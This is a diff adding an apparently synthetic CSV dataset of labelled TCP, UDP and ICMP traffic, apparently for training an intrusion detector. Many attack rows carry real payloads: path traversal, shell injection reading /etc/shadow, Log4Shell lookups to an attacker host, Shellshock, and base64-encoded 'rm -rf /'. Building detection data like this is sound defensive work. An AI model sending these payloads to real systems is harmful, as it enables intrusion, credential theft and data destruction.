@@ -1,0 +1,180 @@
+src_port,dst_port,protocol,packet_length,payload,label
+49152,80,TCP,412,"GET /index.php?page=../../../../etc/passwd HTTP/1.1",1
+49153,80,TCP,502,"POST /upload.php HTTP/1.1; php://input=AAAA",1
+49154,443,TCP,388,"GET /login HTTP/1.1",0
+49155,80,TCP,450,"GET /admin.php?cmd=id",1
+49156,8080,TCP,399,"GET /app/status HTTP/1.1",0
+49157,80,TCP,460,"GET /index.php?page=%2e%2e/%2e%2e/%2e%2e/etc/passwd",1
+49158,443,TCP,510,"GET / HTTP/1.1",0
+49159,80,TCP,418,"POST /submit; ; cat /etc/shadow",1
+49160,80,TCP,432,"GET /search?q=test",0
+49161,443,TCP,520,"GET /products HTTP/1.1",0
+49162,80,TCP,455,"GET /cgi-bin/status?debug=1 ; cat /etc/passwd",1
+49163,80,TCP,478,"GET /index.php?page=php://filter/convert.base64-encode/resource=index.php",1
+49164,80,TCP,457,"GET /admin?cmd=whoami",1
+49165,443,TCP,405,"GET /shop HTTP/1.1",0
+49166,80,TCP,470,"GET /ping?x=${jndi:ldap://attacker.com/a}",1
+49167,80,TCP,452,"POST /form.php data=A",0
+49168,80,TCP,499,"GET /debug?cmd=id&&wget http://test",1
+49169,80,TCP,520,"GET /news",0
+49170,443,TCP,530,"GET /home HTTP/1.1",0
+49171,80,TCP,488,"GET /test?input=${jndi:ldap://test/exp}",1
+49172,80,TCP,520,"GET /assets/logo.png",0
+49173,80,TCP,490,"GET /x?page=../../../../../../etc/hosts",1
+49174,443,TCP,397,"GET /login",0
+49175,80,TCP,492,"() { :;}; echo vulnerable",1
+49176,80,TCP,456,"POST /api/query name=test",0
+49177,80,TCP,510,"GET /path?cmd=id",1
+49178,80,TCP,445,"POST /upload file=AAAA",0
+49179,443,TCP,499,"GET /check",0
+49180,80,TCP,501,"GET /vuln?debug=true;wget test",1
+49181,80,TCP,461,"GET /api/item",0
+49182,80,TCP,475,"GET /cgi-bin/status?info=1",0
+49183,80,TCP,522,"GET /cgi-bin/admin?cmd=id",1
+49184,443,TCP,389,"GET /home",0
+49185,80,TCP,470,"GET /services?input=%24%7Bjndi:ldap://x%7D",1
+49186,443,TCP,415,"GET /images",0
+49187,80,TCP,489,"POST /test.php ; cat /etc/passwd",1
+49188,80,TCP,498,"GET /page",0
+49189,80,TCP,510,"GET /ping?debug=1",0
+49190,443,TCP,402,"GET /",0
+49191,80,TCP,455,"GET /admin?mode=${jndi:ldap://host/a}",1
+49192,80,TCP,498,"GET /article?id=2",0
+49193,443,TCP,457,"GET /account HTTP/1.1",0
+49194,80,TCP,486,"GET /shell?cmd=id",1
+49195,80,TCP,522,"POST /update HTTP/1.1",0
+49196,80,TCP,470,"GET /main?param=../../../../etc/shadow",1
+49197,443,TCP,399,"GET /docs",0
+49198,80,TCP,520,"GET /cgi-bin/test?info=${jndi:ldap://x}",1
+49199,80,TCP,477,"GET /browse",0
+49200,80,TCP,522,"POST /api/submit ; cat /etc/shadow",1
+55001,53,UDP,98,"A? google.com",0
+55002,53,UDP,120,"A? test.com",0
+55003,161,UDP,220,"GET community public system",0
+55004,53,UDP,320,"A? example.com",0
+55005,69,UDP,410,"RRQ boot.cfg",0
+55006,161,UDP,388,"walk system.sysUpTime",0
+55007,53,UDP,450,"A? internal.lan",0
+55008,161,UDP,480,"GET community public hrSystem",0
+55009,69,UDP,505,"WRQ pxelinux.cfg",0
+55010,53,UDP,320,"A? adminpanel.net",0
+55011,69,UDP,412,"RRQ passwd",1
+55012,53,UDP,330,"A? suspicious-domain.net",1
+55013,161,UDP,370,"walk private.iso.org",1
+55014,53,UDP,410,"A? fakeupdate-check.org",1
+55015,69,UDP,455,"WRQ upload.bin",1
+55016,161,UDP,398,"GET community private hrUser",1
+55017,53,UDP,410,"A? malware-checkpoint.com",1
+55018,69,UDP,420,"RRQ shadow",1
+55019,53,UDP,510,"A? tracking-login-reset.net",1
+55020,161,UDP,310,"walk unattended.debug",1
+55021,53,UDP,488,"A? reset-account-help.com",1
+55022,69,UDP,520,"WRQ exploit.txt",1
+55023,53,UDP,445,"A? payload-delivery.net",1
+55024,161,UDP,501,"GET community private hrProcTable",1
+55025,53,UDP,465,"A? burner-update-service.org",1
+55026,69,UDP,399,"RRQ system.ini",1
+55027,53,UDP,420,"A? verify-facebook-check.com",1
+55028,161,UDP,475,"walk iso.org.private.cmd",1
+55029,69,UDP,432,"WRQ data.exe",1
+55030,53,UDP,511,"A? x-attacker.net",1
+55031,161,UDP,410,"walk hrUser ; wget http://x",1
+55032,53,UDP,389,"A? phishing-verify-reset.com",1
+55033,69,UDP,465,"RRQ users.db",1
+55034,161,UDP,470,"GET private.admin table",1
+55035,53,UDP,422,"A? paypal-reset-billing.net",1
+55036,69,UDP,500,"WRQ upload.sh",1
+55037,161,UDP,488,"walk debug.level=1",1
+55038,53,UDP,420,"A? netflix-login-support.net",1
+55039,69,UDP,430,"RRQ passwd.bak",1
+55040,161,UDP,540,"walk hrSWRun ; cat /etc/passwd",1
+55041,53,UDP,398,"A? system-update-warning.org",1
+55042,69,UDP,450,"WRQ bootx64.efi",1
+55043,161,UDP,380,"walk private.userinfo",1
+55044,53,UDP,500,"A? instagram-help-reset.net",1
+55045,69,UDP,420,"RRQ passwords.txt",1
+55046,161,UDP,470,"walk admin.proc debug",1
+55047,53,UDP,421,"A? apple-id-restore-service.com",1
+55048,69,UDP,455,"WRQ backup.tar.gz",1
+55049,161,UDP,415,"walk private.debug.config",1
+55050,53,UDP,498,"A? steam-promo-reset.net",1
+55051,161,UDP,375,"GET community private ; id",1
+55052,69,UDP,410,"RRQ log.txt",1
+55053,53,UDP,521,"A? gateway-reset-verify.com",1
+55054,161,UDP,501,"walk system.users ; wget x",1
+55055,53,UDP,488,"A? fake-security-checkpoint.org",1
+55056,69,UDP,440,"WRQ config.ini",1
+55057,161,UDP,465,"walk hrSystem ; uname -a",1
+55058,53,UDP,470,"A? banking-reset-center.net",1
+55059,69,UDP,512,"RRQ admin.bak",1
+55060,161,UDP,480,"walk private.proc tree",1
+55061,53,UDP,498,"A? security-check-facebook.net",1
+55062,69,UDP,520,"WRQ creds.txt",1
+55063,161,UDP,445,"walk private.debug ; cat shadow",1
+55064,53,UDP,462,"A? google.com",0
+55065,69,UDP,420,"RRQ index.html",0
+55066,161,UDP,390,"walk hrSWTable.info",0
+55067,53,UDP,412,"A? yahoo.com",0
+55068,69,UDP,450,"RRQ boot.img",0
+55069,161,UDP,488,"walk iso.org.public",0
+55070,53,UDP,470,"A? cloudflare.com",0
+55071,69,UDP,420,"RRQ user.jpg",0
+55072,161,UDP,465,"walk SNMPv2-MIB",0
+55073,53,UDP,488,"A? safe-site.net",0
+55074,69,UDP,399,"WRQ report.pdf",0
+55075,161,UDP,475,"walk system.sysDescr",0
+55076,53,UDP,432,"A? ubuntu.com",0
+55077,69,UDP,415,"WRQ firmware.bin",0
+55078,161,UDP,455,"walk network.interfaces",0
+55079,53,UDP,410,"A? debian.org",0
+55080,69,UDP,430,"RRQ video.mp4",0
+55081,161,UDP,410,"walk hrSystem.memory",0
+55082,53,UDP,480,"A? test.domain",0
+55083,69,UDP,399,"WRQ index2.html",0
+55084,161,UDP,498,"walk hrSWInstalled",0
+55085,53,UDP,440,"A? bing.com",0
+55086,69,UDP,420,"RRQ file.txt",0
+55087,161,UDP,410,"walk uptime",0
+55088,53,UDP,470,"A? wikipedia.org",0
+55089,69,UDP,455,"WRQ config.json",0
+55090,161,UDP,421,"walk system.users",0
+55091,53,UDP,498,"A? netlify.com",0
+55092,69,UDP,399,"RRQ document.pdf",0
+55093,161,UDP,470,"walk public.table",0
+55094,53,UDP,421,"A? freebsd.org",0
+55095,69,UDP,430,"RRQ backup.zip",0
+55096,161,UDP,465,"walk MIB-2",0
+55097,53,UDP,462,"A? linux.org",0
+55098,69,UDP,420,"RRQ info.txt",0
+55099,161,UDP,478,"walk hrSWRunIndex",0
+55100,53,UDP,399,"A? google.com",0
+55210,8,ICMP,128,"LKI:cmd=whoami",1
+55211,8,ICMP,140,"LKI:cmd=id",1
+55212,8,ICMP,152,"LKI:cmd=uname -a",1
+55213,8,ICMP,160,"LKI:cmd=ps aux",1
+55214,8,ICMP,176,"LKI:cmd=ls -la",1
+55215,8,ICMP,200,"ICMP_TUN:b64:ZmlsZXM=",1
+55216,8,ICMP,188,"ICMP_TUN:b64:cGFzc3dk",1
+55217,8,ICMP,198,"ICMP_TUN:b64:cm0gLXJmIC8=",1
+55218,8,ICMP,210,"ICMP_EXFIL:b64:c3lzdGVtLWxvZ3M=",1
+55219,8,ICMP,220,"ICMP_EXFIL:b64:dXNlcnM=",1
+55220,8,ICMP,402,"ECHO_OVERSIZE:A"*380",1
+55221,8,ICMP,420,"ECHO_OVERSIZE:padding overflow",1
+55222,8,ICMP,412,"ECHO_DISTORT:weird_ttl_probe",1
+55223,0,ICMP,128,"ICMP_REPLY_TUN:ok:MTIzNDU=",1
+55224,0,ICMP,190,"ICMP_REPLY_TUN:ok:YWJjZGVmZw==",1
+55225,3,ICMP,160,"ICMP_UNREACH_MALFORMED:code=15",1
+55226,3,ICMP,148,"ICMP_UNREACH_MALFORMED:code=7",1
+55227,11,ICMP,175,"ICMP_TIME_EX:deep_scan_signature",1
+55228,11,ICMP,188,"ICMP_TIME_EX:nmap_t5_trace",1
+55229,5,ICMP,200,"ICMP_REDIRECT_FAKE:gw=10.0.0.1",1
+55230,5,ICMP,214,"ICMP_REDIRECT_FAKE:gw=192.168.1.1",1
+55231,13,ICMP,166,"ICMP_TS_TUN:req:b64:c3No",1
+55232,13,ICMP,170,"ICMP_TS_TUN:req:b64:Y3VybA==",1
+55233,17,ICMP,180,"ICMP_MASK_MALFORMED:ffff0000ffff",1
+55234,17,ICMP,182,"ICMP_MASK_MALFORMED:ffffffff0000",1
+55235,8,ICMP,210,"ICMP_SHELLTRY:/bin/sh\x00AAAA",1
+55236,8,ICMP,214,"ICMP_SHELLTRY:/bin/bash\x00BBBB",1
+55237,8,ICMP,202,"ICMP_OLD_SCAN:spp_imcp_fingerprint",1
+55238,8,ICMP,206,"ICMP_OLD_SCAN:wrong_checksum_probe",1
+55239,8,ICMP,219,"ICMP_EVIL_ECHO:%n%n%n%n",1
